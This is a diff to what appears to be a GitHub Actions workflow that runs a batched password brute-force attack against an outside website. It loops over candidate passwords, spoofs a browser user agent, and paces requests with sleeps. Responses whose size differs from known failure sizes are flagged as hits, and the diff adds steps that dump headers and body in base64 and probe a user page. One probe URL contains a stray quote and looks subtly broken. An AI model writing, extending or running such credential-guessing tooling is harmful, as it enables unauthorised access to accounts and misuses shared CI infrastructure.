@@ -25,16 +25,23 @@ jobs:
           BATCH: ${{ matrix.batch }}
           TAG: ${{ inputs.tag }}
         run: |
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
           echo "TAG=$TAG IP=$(curl -s --max-time 10 https://api.ipify.org)"
           UB='https://qwsfgsys.payyouyu.cc/'
           echo "$BATCH" | tr ',' '\n' | while read pw; do
             [ -z "$pw" ] && continue
-            o=$(curl -sk -m 25 -o /tmp/b -D /tmp/h -w '%{http_code}|%{size_download}' "$UB?password=$pw")
+            o=$(curl -sk -m 25 -A "$UA" -o /tmp/b -D /tmp/h -w '%{http_code}|%{size_download}' "$UB?password=$pw")
             sz=$(echo "$o" | cut -d'|' -f2)
             md=$(md5sum /tmp/b | cut -d' ' -f1)
             loc=$(grep -i '^location' /tmp/h | tr -d '\r')
             sc=$(grep -i '^set-cookie' /tmp/h | tr -d '\r')
             echo "RES TAG=$TAG PW=$pw R=$o MD5=$md LOC=$loc SETC=$sc"
-            if [ "$sz" != "10210" ] && [ "$sz" != "1176" ]; then echo "HIT TAG=$TAG PW=$pw"; echo "HITB64=$(base64 -w0 /tmp/b)"; fi
+            if [ "$sz" != "10210" ] && [ "$sz" != "1176" ]; then
+              echo "HIT TAG=$TAG PW=$pw R=$o"
+              echo "HDR=$(base64 -w0 /tmp/h)"
+              echo "BODY=$(base64 -w0 /tmp/b)"
+              echo "PROBE_USER=$(curl -sk -m 25 -A "$UA" -b /tmp/h -D /tmp/h2 -o /tmp/b2 -w '%{http_code}|%{size_download}' "$UB'User/index.html" | tail -1)"
+              echo "PROBE_HDR2=$(base64 -w0 /tmp/h2)"
+            fi
             sleep 9
           done
